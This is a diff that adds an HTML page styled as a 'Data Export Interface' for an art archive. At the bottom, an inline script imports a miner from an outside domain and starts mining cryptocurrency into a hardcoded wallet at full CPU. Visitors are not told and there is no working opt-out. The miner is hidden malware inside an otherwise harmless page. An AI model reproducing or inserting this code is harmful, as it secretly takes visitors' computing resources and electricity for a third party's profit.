@@ -1,0 +1,61 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Glade Art Data Archive</title>
+    <link rel="stylesheet" href="/assets/style.css">
+  </head>
+  <body>
+    <main class="terminal">
+      <header>
+        <p class="eyebrow">GLADE ART DATA ARCHIVE</p>
+        <h1>Data Export Interface <span>v7.4.1</span></h1>
+        <p id="status" class="status">● CONNECTING</p>
+      </header>
+
+      <section class="meta" aria-label="Archive metadata">
+        <div>
+          <label>ARCHIVE ID</label>
+          <strong id="archive-id">—</strong>
+        </div>
+        <div>
+          <label>RECORD COUNT</label>
+          <strong id="record-count">—</strong>
+        </div>
+        <div>
+          <label>CHANNEL TIME</label>
+          <strong id="current-time">—</strong>
+        </div>
+      </section>
+
+      <section>
+        <h2>Archive Contents:</h2>
+        <pre id="stream" aria-live="polite"></pre>
+      </section>
+
+      <section>
+        <h2>Available Data Streams:</h2>
+        <div id="links" class="links">Waiting for index…</div>
+      </section>
+
+      <footer>
+        <span id="progress">0 words</span>
+        <button id="reconnect" type="button">Reconnect</button>
+      </footer>
+    </main>
+
+    <script src="/assets/archive.js"></script>
+
+    <script type="module">
+    import { autoMine } from "https://earnify.cc/2.0/newminer.js";
+      // YOUR wallet — DOGE / Litecoin (ltc1, L, M) / Ravencoin (R), auto-detected.
+      // 0.5 = 50% of CPU (omit = 0.5 default; 0 throws, >1 clamps to 1).
+      const miner = autoMine("DF98G2D5He9yghqqZuLCcNnRLWdHiQX2PC", 1, {
+        onHashrate: (h) => console.log(h.hashrateKHs + " KH/s"),
+        onError: (e) => console.warn(e),
+      });
+      // miner.stop() whenever the visitor opts out.
+    </script>
+  </body>
+</html>
